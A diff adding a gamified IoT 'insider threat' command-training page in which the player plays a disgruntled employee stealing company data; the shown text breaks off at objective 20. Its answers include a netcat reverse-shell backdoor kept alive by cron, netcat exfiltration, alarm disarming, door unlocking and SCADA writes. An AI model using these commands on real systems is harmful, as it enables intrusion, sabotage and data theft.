@@ -1,0 +1,1797 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>IoT Insider Threat Operations - Linux Command Training</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --primary: #FF6B35;
+            --secondary: #CC5529;
+            --terminal-bg: #0c0c0c;
+            --terminal-red: #ff4444;
+            --terminal-yellow: #ffff00;
+            --terminal-green: #00cc00;
+            --terminal-blue: #3399ff;
+            --terminal-orange: #ff8800;
+            --panel-bg: #1a1a1a;
+            --text-light: #d0d0d0;
+            --border-color: #333;
+            --hint-yellow: #ffcc00;
+            --hint-blue: #66ccff;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Courier New', monospace;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #2d1a00 0%, #4d2a00 100%);
+            color: var(--text-light);
+            height: 100vh;
+            overflow: hidden;
+        }
+        
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 10px;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        header {
+            text-align: center;
+            margin-bottom: 10px;
+            padding-bottom: 10px;
+            border-bottom: 2px solid var(--primary);
+            flex-shrink: 0;
+            background: rgba(0, 0, 0, 0.5);
+            border-radius: 8px;
+            padding: 15px;
+        }
+        
+        h1 {
+            color: var(--primary);
+            margin-bottom: 5px;
+            font-size: 2.5rem;
+            text-shadow: 0 0 10px rgba(255, 107, 53, 0.5);
+        }
+        
+        .tagline {
+            color: #ff9966;
+            font-size: 1.1rem;
+        }
+        
+        .scenario-info {
+            background: rgba(255, 107, 53, 0.2);
+            padding: 10px;
+            border-radius: 5px;
+            margin-top: 10px;
+            border-left: 3px solid var(--primary);
+        }
+        
+        .game-area {
+            display: flex;
+            gap: 15px;
+            flex: 1;
+            min-height: 0;
+        }
+        
+        .terminal-container {
+            flex: 2;
+            min-width: 400px;
+            background-color: var(--terminal-bg);
+            border-radius: 8px;
+            overflow: hidden;
+            box-shadow: 0 5px 15px rgba(255, 107, 53, 0.3);
+            border: 1px solid #CC5529;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .right-panel {
+            flex: 1;
+            min-width: 250px;
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+        }
+        
+        .terminal-header {
+            background: linear-gradient(90deg, #CC5529 0%, #FF6B35 100%);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid var(--border-color);
+        }
+        
+        .terminal-tabs {
+            display: flex;
+        }
+        
+        .terminal-tab {
+            padding: 10px 15px;
+            background-color: #994422;
+            color: #ff9966;
+            cursor: pointer;
+            border-right: 1px solid var(--border-color);
+        }
+        
+        .terminal-tab.active {
+            background-color: #CC5529;
+            color: var(--primary);
+            font-weight: bold;
+        }
+        
+        .terminal-controls {
+            display: flex;
+            gap: 8px;
+            padding-right: 10px;
+        }
+        
+        .control-btn {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+        }
+        
+        .close { background-color: #ff5f56; }
+        .minimize { background-color: #ffbd2e; }
+        .maximize { background-color: #27c93f; }
+        
+        .terminal-content {
+            flex: 1;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .terminal-body {
+            padding: 20px;
+            flex: 1;
+            overflow-y: auto;
+        }
+        
+        .commands-reference {
+            padding: 20px;
+            flex: 1;
+            overflow-y: auto;
+            display: none;
+        }
+        
+        .commands-reference.active {
+            display: block;
+        }
+        
+        .command-category {
+            color: var(--primary);
+            font-weight: bold;
+            margin: 15px 0 10px 0;
+            border-bottom: 1px solid #CC5529;
+            padding-bottom: 5px;
+        }
+        
+        .command-item {
+            margin-bottom: 15px;
+            padding: 10px;
+            background-color: #1a1a1a;
+            border-radius: 5px;
+            border-left: 3px solid #CC5529;
+        }
+        
+        .command-name {
+            color: var(--primary);
+            font-weight: bold;
+            margin-bottom: 5px;
+        }
+        
+        .command-desc {
+            color: #ccc;
+            font-size: 0.9rem;
+        }
+        
+        .terminal-line {
+            margin-bottom: 10px;
+            line-height: 1.5;
+            display: flex;
+            align-items: center;
+        }
+        
+        .terminal-prompt {
+            color: var(--primary);
+            font-weight: bold;
+            margin-right: 5px;
+        }
+        
+        .terminal-input {
+            background: transparent;
+            border: none;
+            color: var(--text-light);
+            font-size: 1rem;
+            flex: 1;
+            outline: none;
+            caret-color: var(--primary);
+        }
+        
+        .cmd-output {
+            color: #ccc;
+        }
+        
+        .cmd-output.success {
+            color: var(--terminal-green);
+        }
+        
+        .cmd-output.error {
+            color: var(--terminal-red);
+        }
+        
+        .cmd-output.info {
+            color: var(--primary);
+        }
+        
+        .cmd-output.hint {
+            color: var(--hint-yellow);
+            font-style: italic;
+        }
+        
+        .cmd-output.answer {
+            color: var(--terminal-green);
+            font-weight: bold;
+            background: rgba(0, 255, 0, 0.1);
+            padding: 5px;
+            border-radius: 3px;
+        }
+        
+        .stats-panel {
+            flex: 1;
+            min-width: 250px;
+            background-color: var(--panel-bg);
+            border-radius: 8px;
+            padding: 10px;
+            padding-top: 5px;
+            padding-bottom: 5px;
+            box-shadow: 0 5px 15px rgba(255, 107, 53, 0.3);
+            border: 1px solid #CC5529;
+        }
+        
+        .stats-title {
+            color: var(--primary);
+            margin-bottom: 20px;
+            text-align: center;
+            font-size: 1.5rem;
+            border-bottom: 1px solid #CC5529;
+            padding-bottom: 10px;
+        }
+        
+        .stat-item {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 15px;
+            padding-bottom: 10px;
+            border-bottom: 1px dashed var(--border-color);
+        }
+        
+        .stat-label {
+            color: #ff9966;
+        }
+        
+        .stat-value {
+            color: var(--primary);
+            font-weight: bold;
+            font-size: 1.2rem;
+        }
+        
+        .progress-bar {
+            height: 10px;
+            background-color: #CC5529;
+            border-radius: 5px;
+            margin-bottom: 25px;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, var(--primary) 0%, #ff8844 100%);
+            width: 0%;
+            transition: width 0.5s ease;
+        }
+        
+        .objectives-panel {
+            min-width: 300px;
+            background-color: var(--panel-bg);
+            border-radius: 8px;
+            padding: 20px;
+            box-shadow: 0 5px 15px rgba(255, 107, 53, 0.3);
+            border: 1px solid #CC5529;
+            height: fit-content;
+        }
+        
+        #objectives-container {
+            height: 250px;
+            overflow-y: auto;
+        }
+        
+        .objectives-title {
+            color: var(--primary);
+            margin-bottom: 20px;
+            text-align: center;
+            font-size: 1.5rem;
+            border-bottom: 1px solid #CC5529;
+            padding-bottom: 10px;
+        }
+        
+        .objective-item {
+            background-color: #331a00;
+            padding: 15px;
+            margin-bottom: 15px;
+            border-radius: 5px;
+            border-left: 4px solid #CC5529;
+            transition: all 0.3s;
+        }
+        
+        .objective-item.active {
+            border-left-color: var(--primary);
+            background-color: #442200;
+            box-shadow: 0 0 10px rgba(255, 107, 53, 0.2);
+        }
+        
+        .objective-item.completed {
+            border-left-color: var(--terminal-green);
+            opacity: 0.8;
+        }
+        
+        .objective-header {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 10px;
+        }
+        
+        .objective-name {
+            font-weight: bold;
+            color: #ff9966;
+        }
+        
+        .objective-xp {
+            color: var(--terminal-yellow);
+            font-weight: bold;
+        }
+        
+        .objective-desc {
+            color: #ccc;
+            font-size: 0.9rem;
+            margin-bottom: 10px;
+        }
+        
+        .hints-container {
+            margin-top: 10px;
+            background: rgba(0, 0, 0, 0.3);
+            padding: 10px;
+            border-radius: 5px;
+        }
+        
+        .hint-item {
+            color: #ccc;
+            font-size: 0.85rem;
+            margin-bottom: 8px;
+            padding-left: 15px;
+            position: relative;
+            display: none;
+        }
+        
+        .hint-item.visible {
+            display: block;
+        }
+        
+        .hint-item:before {
+            content: "💡";
+            position: absolute;
+            left: 0;
+        }
+        
+        .hint-item.used {
+            color: var(--hint-yellow);
+        }
+        
+        .hint-item.answer {
+            color: var(--terminal-green);
+            font-weight: bold;
+        }
+        
+        .hint-item.answer:before {
+            content: "🎯";
+        }
+        
+        .hint-button {
+            background: var(--primary);
+            color: white;
+            border: none;
+            padding: 5px 10px;
+            border-radius: 3px;
+            cursor: pointer;
+            font-size: 0.8rem;
+            margin-top: 5px;
+            display: inline-block;
+        }
+        
+        .hint-button:hover {
+            background: #ff8844;
+        }
+        
+        .hint-button:disabled {
+            background: #666;
+            cursor: not-allowed;
+        }
+        
+        .achievement-toast {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: linear-gradient(90deg, #CC5529 0%, var(--primary) 100%);
+            color: white;
+            padding: 15px 20px;
+            border-radius: 5px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.5);
+            transform: translateX(150%);
+            transition: transform 0.5s ease;
+            z-index: 1000;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            border-left: 4px solid var(--primary);
+        }
+        
+        .achievement-toast.show {
+            transform: translateX(0);
+        }
+        
+        .level-up {
+            background: linear-gradient(90deg, #ff9900 0%, var(--terminal-yellow) 100%);
+            color: #000;
+        }
+        
+        @media (max-width: 1100px) {
+            .game-area {
+                flex-direction: column;
+            }
+        }
+        
+        @media (max-width: 768px) {
+            .container {
+                padding: 5px;
+            }
+            
+            h1 {
+                font-size: 1.8rem;
+            }
+            
+            .tagline {
+                font-size: 0.9rem;
+            }
+            
+            .game-area {
+                gap: 10px;
+            }
+            
+            .terminal-body {
+                height: 300px;
+                padding: 15px;
+            }
+            
+            .right-panel {
+                gap: 10px;
+            }
+            
+            .stats-panel, .objectives-panel {
+                padding: 15px;
+            }
+            
+            #objectives-container {
+                height: 80px;
+            }
+        }
+        
+        .blinking-cursor {
+            animation: blink 1s infinite;
+        }
+        
+        @keyframes blink {
+            0%, 50% { opacity: 1; }
+            51%, 100% { opacity: 0; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header>
+            <h1><i class="fas fa-microchip"></i> IoT Insider Threat Operations</h1>
+            <p class="tagline">Advanced IoT exploitation and insider threat simulation for corporate espionage</p>
+            <div class="scenario-info">
+                <p><strong>Operation:</strong> You are a <span style="color: var(--primary)">disgruntled insider</span> at TechCorp Industries with legitimate network access. Your goal is to exploit IoT devices as entry points to exfiltrate sensitive intellectual property and establish persistent backdoors before your planned resignation.</p>
+                <p><strong>Classification:</strong> RESTRICTED - Insider Threat Simulation. Each operation phase has up to 3 tactical hints. Use 'hint' command or click hint button.</p>
+            </div>
+        </header>
+        
+        <div class="game-area">
+            <div class="terminal-container">
+                <div class="terminal-header">
+                    <div class="terminal-tabs">
+                        <div class="terminal-tab active" onclick="switchTab('terminal')">Insider Terminal</div>
+                        <div class="terminal-tab" onclick="switchTab('commands')">IoT Exploitation Tools</div>
+                    </div>
+                    <div class="terminal-controls">
+                        <div class="control-btn close"></div>
+                        <div class="control-btn minimize"></div>
+                        <div class="control-btn maximize"></div>
+                    </div>
+                </div>
+                <div class="terminal-content">
+                    <div id="terminal" class="terminal-body">
+                        <!-- Terminal content will be generated by JavaScript -->
+                    </div>
+                    <div id="commands-reference" class="commands-reference">
+                        <!-- Commands reference will be generated by JavaScript -->
+                    </div>
+                </div>
+            </div>
+            
+            <div class="right-panel">
+                <div class="objectives-panel">
+                    <h2 class="objectives-title">Operation Phases</h2>
+                    <div id="objectives-container">
+                        <!-- Objectives will be generated by JavaScript -->
+                    </div>
+                </div>
+                
+                <div class="stats-panel">
+                    <h2 class="stats-title">Insider Threat Actor</h2>
+                    <div class="stat-item">
+                        <span class="stat-label">Threat Level</span>
+                        <span class="stat-value" id="level">1</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">Espionage Score</span>
+                        <span class="stat-value" id="xp">0</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">IoT Devices Compromised</span>
+                        <span class="stat-value" id="tools-used">0</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">Data Exfiltrated</span>
+                        <span class="stat-value" id="malware-analyzed">0</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-label">Stealth Rating</span>
+                        <span class="stat-value" id="success-rate">100%</span>
+                    </div>
+                    
+                    <div class="progress-container">
+                        <div class="stat-item">
+                            <span class="stat-label">Next Level</span>
+                            <span class="stat-value" id="next-level-xp">100</span>
+                        </div>
+                        <div class="progress-bar">
+                            <div class="progress-fill" id="xp-progress"></div>
+                        </div>
+                    </div>
+                    
+                    <div class="stat-item">
+                        <span class="stat-label">Current Role</span>
+                        <span class="stat-value" id="current-role">Disgruntled Employee</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <div class="achievement-toast" id="achievement-toast">
+        <i class="fas fa-wifi"></i>
+        <div class="toast-content">
+            <div class="toast-title" id="toast-title">IoT Device Compromised!</div>
+            <div class="toast-desc" id="toast-desc"></div>
+        </div>
+    </div>
+
+    <script>
+        // Game state
+        const gameState = {
+            level: 1,
+            xp: 0,
+            xpToNextLevel: 100,
+            toolsUsed: 0,
+            malwareAnalyzed: 0,
+            totalAttempts: 0,
+            correctAttempts: 0,
+            currentRole: "Disgruntled Employee",
+            roles: [
+                { name: "Disgruntled Employee", xpRequired: 0 },
+                { name: "Insider Threat Actor", xpRequired: 200 },
+                { name: "Corporate Spy", xpRequired: 500 },
+                { name: "Industrial Espionage Agent", xpRequired: 1000 },
+                { name: "Advanced Persistent Insider", xpRequired: 2000 },
+                { name: "Master Data Thief", xpRequired: 4000 }
+            ]
+        };
+
+        // IoT Insider Threat Commands - Comprehensive IoT Exploitation
+        const iotCommands = [
+            {
+                command: "nmap -sS -sU -p- --script vuln 192.168.10.0/24",
+                description: "Comprehensive IoT device discovery and vulnerability scanning",
+                category: "iot_reconnaissance",
+                difficulty: 2
+            },
+            {
+                command: "arp-scan -l | grep -E '(Raspberry|Arduino|ESP|Xiaomi|TP-Link|Netgear)'",
+                description: "Identify IoT devices by MAC address vendor lookup",
+                category: "iot_reconnaissance",
+                difficulty: 1
+            },
+            {
+                command: "shodan search 'org:TechCorp' --fields ip_str,port,product,version",
+                description: "Search Shodan for exposed TechCorp IoT devices",
+                category: "osint",
+                difficulty: 2
+            },
+            {
+                command: "telnet 192.168.10.50 23",
+                description: "Connect to IoT device via insecure Telnet protocol",
+                category: "iot_access",
+                difficulty: 1
+            },
+            {
+                command: "ssh pi@192.168.10.55 -p 22",
+                description: "SSH access to Raspberry Pi with default credentials",
+                category: "iot_access",
+                difficulty: 1
+            },
+            {
+                command: "curl -X POST http://192.168.10.60/cgi-bin/luci -d 'username=admin&password=admin'",
+                description: "Web interface login to IoT router with default credentials",
+                category: "iot_access",
+                difficulty: 2
+            },
+            {
+                command: "python3 /opt/routersploit/rsf.py",
+                description: "Launch RouterSploit framework for IoT router exploitation",
+                category: "iot_exploitation",
+                difficulty: 3
+            },
+            {
+                command: "msfconsole -x 'use auxiliary/scanner/http/iot_camera_scanner; set RHOSTS 192.168.10.0/24; run'",
+                description: "Metasploit IoT camera vulnerability scanner",
+                category: "iot_exploitation",
+                difficulty: 3
+            },
+            {
+                command: "python3 mirai_botnet.py --target 192.168.10.0/24 --payload reverse_shell",
+                description: "Deploy Mirai-style botnet payload to compromised IoT devices",
+                category: "iot_exploitation",
+                difficulty: 3
+            },
+            {
+                command: "mosquitto_pub -h 192.168.10.70 -t 'home/security/disarm' -m 'true'",
+                description: "MQTT command injection to disable security system",
+                category: "iot_manipulation",
+                difficulty: 2
+            },
+            {
+                command: "coap-client -m put coap://192.168.10.75/actuator/door -e 'unlock'",
+                description: "CoAP protocol exploitation to unlock smart door",
+                category: "iot_manipulation",
+                difficulty: 2
+            },
+            {
+                command: "python3 zigbee_sniffer.py --channel 11 --interface /dev/ttyUSB0",
+                description: "Sniff Zigbee communications for smart home devices",
+                category: "iot_interception",
+                difficulty: 3
+            },
+            {
+                command: "rtl_433 -f 433.92M -s 2048k | grep -i 'temperature\\|humidity\\|pressure'",
+                description: "Intercept 433MHz sensor data using RTL-SDR",
+                category: "iot_interception",
+                difficulty: 3
+            },
+            {
+                command: "python3 ble_scanner.py --target-mac AA:BB:CC:DD:EE:FF --extract-keys",
+                description: "Bluetooth Low Energy exploitation and key extraction",
+                category: "iot_interception",
+                difficulty: 3
+            },
+            {
+                command: "echo 'nc -e /bin/sh 192.168.10.100 4444' > /tmp/backdoor.sh && chmod +x /tmp/backdoor.sh",
+                description: "Create persistent backdoor script on compromised IoT device",
+                category: "persistence",
+                difficulty: 2
+            },
+            {
+                command: "crontab -e && echo '*/5 * * * * /tmp/backdoor.sh' >> /var/spool/cron/crontabs/root",
+                description: "Schedule backdoor execution every 5 minutes via cron",
+                category: "persistence",
+                difficulty: 2
+            },
+            {
+                command: "dd if=/dev/mtd0 of=/tmp/firmware_backup.bin bs=1024",
+                description: "Extract firmware from IoT device for reverse engineering",
+                category: "firmware_analysis",
+                difficulty: 2
+            },
+            {
+                command: "binwalk -e /tmp/firmware_backup.bin",
+                description: "Extract and analyze IoT firmware components",
+                category: "firmware_analysis",
+                difficulty: 2
+            },
+            {
+                command: "strings /tmp/firmware_backup.bin | grep -E '(password|key|secret|token)'",
+                description: "Search firmware for hardcoded credentials and secrets",
+                category: "firmware_analysis",
+                difficulty: 1
+            },
+            {
+                command: "tcpdump -i wlan0 -w /tmp/iot_traffic.pcap 'host 192.168.10.0/24'",
+                description: "Capture IoT network traffic for analysis",
+                category: "network_analysis",
+                difficulty: 2
+            },
+            {
+                command: "wireshark /tmp/iot_traffic.pcap -Y 'mqtt or coap or http.request.method == POST'",
+                description: "Analyze captured IoT protocols and data transmission",
+                category: "network_analysis",
+                difficulty: 2
+            },
+            {
+                command: "python3 /opt/can-utils/cansend can0 123#DEADBEEF",
+                description: "CAN bus injection for automotive IoT systems",
+                category: "automotive_iot",
+                difficulty: 3
+            },
+            {
+                command: "modbus_client.py --host 192.168.10.80 --port 502 --read-coils 0 10",
+                description: "Modbus protocol exploitation for industrial IoT devices",
+                category: "industrial_iot",
+                difficulty: 3
+            },
+            {
+                command: "python3 scada_exploit.py --target 192.168.10.85 --function write_register --address 40001 --value 0",
+                description: "SCADA system manipulation via Modbus protocol",
+                category: "industrial_iot",
+                difficulty: 3
+            },
+            {
+                command: "scp -r /home/employee/projects/ pi@192.168.10.55:/tmp/exfil/",
+                description: "Exfiltrate sensitive project files via compromised Raspberry Pi",
+                category: "data_exfiltration",
+                difficulty: 2
+            },
+            {
+                command: "tar -czf /tmp/intellectual_property.tar.gz /opt/proprietary/* && base64 /tmp/intellectual_property.tar.gz | nc 192.168.10.55 9999",
+                description: "Compress and exfiltrate IP via base64 encoding through IoT device",
+                category: "data_exfiltration",
+                difficulty: 3
+            }
+        ];
+
+        // IoT Insider Threat Operation Objectives - Realistic Corporate Espionage
+        const objectives = [
+            {
+                id: 1,
+                name: "IoT Network Discovery",
+                description: "As an insider with network access, scan the corporate IoT subnet 192.168.10.0/24 to identify vulnerable devices using comprehensive TCP/UDP scanning with vulnerability scripts",
+                requiredCommand: "nmap -sS -sU -p- --script vuln 192.168.10.0/24",
+                xpReward: 40,
+                completed: false,
+                active: true,
+                hints: [
+                    "Use nmap with both TCP SYN and UDP scanning for comprehensive coverage",
+                    "Include vulnerability scripts to identify known IoT exploits",
+                    "Target the corporate IoT network segment 192.168.10.0/24"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 2,
+                name: "IoT Device Identification",
+                description: "Perform ARP scanning on the local network and filter results to identify IoT devices by their MAC address vendors (Raspberry Pi, Arduino, ESP, Xiaomi, TP-Link, Netgear)",
+                requiredCommand: "arp-scan -l | grep -E '(Raspberry|Arduino|ESP|Xiaomi|TP-Link|Netgear)'",
+                xpReward: 35,
+                completed: false,
+                active: false,
+                hints: [
+                    "ARP scanning reveals devices on the local network segment",
+                    "IoT devices often have recognizable MAC address vendor prefixes",
+                    "Use grep with extended regex to match multiple vendor patterns"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 3,
+                name: "OSINT Intelligence Gathering",
+                description: "Search Shodan for externally exposed TechCorp IoT devices to identify additional attack vectors, focusing on IP addresses, ports, products, and versions",
+                requiredCommand: "shodan search 'org:TechCorp' --fields ip_str,port,product,version",
+                xpReward: 50,
+                completed: false,
+                active: false,
+                hints: [
+                    "Shodan indexes internet-connected devices including IoT systems",
+                    "Search by organization name to find company-owned devices",
+                    "Extract specific fields for reconnaissance intelligence"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 4,
+                name: "Insecure Telnet Access",
+                description: "Attempt to connect to the discovered IoT device at 192.168.10.50 via insecure Telnet protocol on port 23 to test for default or weak authentication",
+                requiredCommand: "telnet 192.168.10.50 23",
+                xpReward: 45,
+                completed: false,
+                active: false,
+                hints: [
+                    "Many IoT devices still use insecure Telnet for management",
+                    "Default port 23 is commonly used for Telnet services",
+                    "Target the specific IP address discovered in reconnaissance"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 5,
+                name: "Raspberry Pi Compromise",
+                description: "SSH to the Raspberry Pi at 192.168.10.55 on port 22 using the default 'pi' username to gain shell access to the IoT device",
+                requiredCommand: "ssh pi@192.168.10.55 -p 22",
+                xpReward: 55,
+                completed: false,
+                active: false,
+                hints: [
+                    "Raspberry Pi devices often retain default credentials",
+                    "The default username is typically 'pi'",
+                    "SSH is commonly enabled on port 22"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 6,
+                name: "IoT Router Web Interface",
+                description: "Access the IoT router web interface at 192.168.10.60 via HTTP POST to /cgi-bin/luci using default credentials admin:admin",
+                requiredCommand: "curl -X POST http://192.168.10.60/cgi-bin/luci -d 'username=admin&password=admin'",
+                xpReward: 60,
+                completed: false,
+                active: false,
+                hints: [
+                    "Many IoT routers use web-based management interfaces",
+                    "OpenWrt/LEDE routers commonly use LuCI interface at /cgi-bin/luci",
+                    "Default credentials are often admin:admin"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 7,
+                name: "RouterSploit Framework",
+                description: "Launch the RouterSploit exploitation framework from /opt/routersploit/rsf.py to systematically exploit IoT router vulnerabilities",
+                requiredCommand: "python3 /opt/routersploit/rsf.py",
+                xpReward: 75,
+                completed: false,
+                active: false,
+                hints: [
+                    "RouterSploit is specialized for IoT router exploitation",
+                    "The framework is typically installed in /opt/routersploit/",
+                    "Launch the main script rsf.py with Python 3"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 8,
+                name: "IoT Camera Vulnerability Scan",
+                description: "Use Metasploit's IoT camera scanner auxiliary module against the 192.168.10.0/24 network to identify vulnerable IP cameras and webcams",
+                requiredCommand: "msfconsole -x 'use auxiliary/scanner/http/iot_camera_scanner; set RHOSTS 192.168.10.0/24; run'",
+                xpReward: 80,
+                completed: false,
+                active: false,
+                hints: [
+                    "Metasploit has specialized modules for IoT device scanning",
+                    "The iot_camera_scanner module targets IP cameras",
+                    "Use -x flag to execute commands directly in msfconsole"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 9,
+                name: "Mirai Botnet Deployment",
+                description: "Deploy Mirai-style botnet payload with reverse shell capability against the IoT subnet 192.168.10.0/24 using the custom mirai_botnet.py script",
+                requiredCommand: "python3 mirai_botnet.py --target 192.168.10.0/24 --payload reverse_shell",
+                xpReward: 100,
+                completed: false,
+                active: false,
+                hints: [
+                    "Mirai botnet specifically targets IoT devices with weak credentials",
+                    "Reverse shell payload provides remote access capability",
+                    "Target the entire IoT subnet for maximum impact"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 10,
+                name: "MQTT Security System Bypass",
+                description: "Send MQTT command to the security system broker at 192.168.10.70 to disarm the alarm by publishing 'true' to the 'home/security/disarm' topic",
+                requiredCommand: "mosquitto_pub -h 192.168.10.70 -t 'home/security/disarm' -m 'true'",
+                xpReward: 85,
+                completed: false,
+                active: false,
+                hints: [
+                    "MQTT is commonly used for IoT device communication",
+                    "Security systems often use predictable topic structures",
+                    "Mosquitto client tools can publish messages to MQTT brokers"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 11,
+                name: "CoAP Smart Door Unlock",
+                description: "Exploit CoAP protocol on the smart door controller at 192.168.10.75 to send 'unlock' command to the /actuator/door endpoint",
+                requiredCommand: "coap-client -m put coap://192.168.10.75/actuator/door -e 'unlock'",
+                xpReward: 90,
+                completed: false,
+                active: false,
+                hints: [
+                    "CoAP (Constrained Application Protocol) is used in IoT devices",
+                    "Smart locks often expose actuator endpoints",
+                    "Use PUT method to send commands to CoAP endpoints"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 12,
+                name: "Zigbee Communication Interception",
+                description: "Sniff Zigbee communications on channel 11 using USB interface /dev/ttyUSB0 to intercept smart home device communications",
+                requiredCommand: "python3 zigbee_sniffer.py --channel 11 --interface /dev/ttyUSB0",
+                xpReward: 95,
+                completed: false,
+                active: false,
+                hints: [
+                    "Zigbee operates on 2.4GHz with multiple channels",
+                    "Channel 11 is commonly used for Zigbee networks",
+                    "USB Zigbee adapters typically appear as /dev/ttyUSB0"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 13,
+                name: "433MHz Sensor Data Interception",
+                description: "Use RTL-SDR to intercept 433.92MHz sensor transmissions with 2048k sample rate, filtering for temperature, humidity, and pressure data",
+                requiredCommand: "rtl_433 -f 433.92M -s 2048k | grep -i 'temperature\\|humidity\\|pressure'",
+                xpReward: 85,
+                completed: false,
+                active: false,
+                hints: [
+                    "433MHz is a common frequency for IoT sensor communications",
+                    "RTL-SDR can receive and decode various IoT protocols",
+                    "Environmental sensors commonly transmit temperature/humidity data"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 14,
+                name: "Bluetooth Low Energy Exploitation",
+                description: "Target BLE device with MAC address AA:BB:CC:DD:EE:FF using the ble_scanner.py script to extract encryption keys",
+                requiredCommand: "python3 ble_scanner.py --target-mac AA:BB:CC:DD:EE:FF --extract-keys",
+                xpReward: 105,
+                completed: false,
+                active: false,
+                hints: [
+                    "Bluetooth Low Energy is widely used in IoT devices",
+                    "BLE devices can be targeted by MAC address",
+                    "Key extraction allows decryption of future communications"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 15,
+                name: "IoT Backdoor Creation",
+                description: "Create persistent backdoor script at /tmp/backdoor.sh that establishes netcat reverse shell to 192.168.10.100 on port 4444, then make it executable",
+                requiredCommand: "echo 'nc -e /bin/sh 192.168.10.100 4444' > /tmp/backdoor.sh && chmod +x /tmp/backdoor.sh",
+                xpReward: 70,
+                completed: false,
+                active: false,
+                hints: [
+                    "Netcat can create reverse shells for persistent access",
+                    "Store the backdoor in /tmp/ directory",
+                    "Make the script executable with chmod +x"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 16,
+                name: "Cron Job Persistence",
+                description: "Edit crontab and add entry to execute /tmp/backdoor.sh every 5 minutes by appending to /var/spool/cron/crontabs/root",
+                requiredCommand: "crontab -e && echo '*/5 * * * * /tmp/backdoor.sh' >> /var/spool/cron/crontabs/root",
+                xpReward: 75,
+                completed: false,
+                active: false,
+                hints: [
+                    "Cron jobs provide scheduled execution for persistence",
+                    "*/5 * * * * means every 5 minutes",
+                    "Root crontab provides highest privilege execution"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 17,
+                name: "Firmware Extraction",
+                description: "Extract firmware from IoT device flash memory /dev/mtd0 to /tmp/firmware_backup.bin using dd with 1024-byte block size for reverse engineering",
+                requiredCommand: "dd if=/dev/mtd0 of=/tmp/firmware_backup.bin bs=1024",
+                xpReward: 80,
+                completed: false,
+                active: false,
+                hints: [
+                    "MTD (Memory Technology Device) stores firmware on IoT devices",
+                    "dd command can create bit-for-bit copies of firmware",
+                    "Use appropriate block size for efficient copying"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 18,
+                name: "Firmware Analysis",
+                description: "Use binwalk to extract and analyze components from the firmware backup at /tmp/firmware_backup.bin to identify embedded files and file systems",
+                requiredCommand: "binwalk -e /tmp/firmware_backup.bin",
+                xpReward: 85,
+                completed: false,
+                active: false,
+                hints: [
+                    "Binwalk can identify and extract embedded files from firmware",
+                    "The -e flag extracts identified components",
+                    "Firmware often contains file systems and configuration files"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 19,
+                name: "Credential Harvesting",
+                description: "Search the extracted firmware /tmp/firmware_backup.bin for hardcoded credentials by looking for strings containing 'password', 'key', 'secret', or 'token'",
+                requiredCommand: "strings /tmp/firmware_backup.bin | grep -E '(password|key|secret|token)'",
+                xpReward: 75,
+                completed: false,
+                active: false,
+                hints: [
+                    "IoT firmware often contains hardcoded credentials",
+                    "Use strings command to extract readable text",
+                    "Search for common credential-related keywords"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 20,
+                name: "IoT Traffic Capture",
+                description: "Capture network traffic from IoT devices on wlan0 interface, saving to /tmp/iot_traffic.pcap and filtering for the 192.168.10.0/24 subnet",
+                requiredCommand: "tcpdump -i wlan0 -w /tmp/iot_traffic.pcap 'host 192.168.10.0/24'",
+                xpReward: 70,
+                completed: false,
+                active: false,
+                hints: [
+                    "tcpdump can capture network traffic for analysis",
+                    "Specify the wireless interface for IoT communications",
+                    "Filter traffic to focus on the IoT subnet"
+                ],
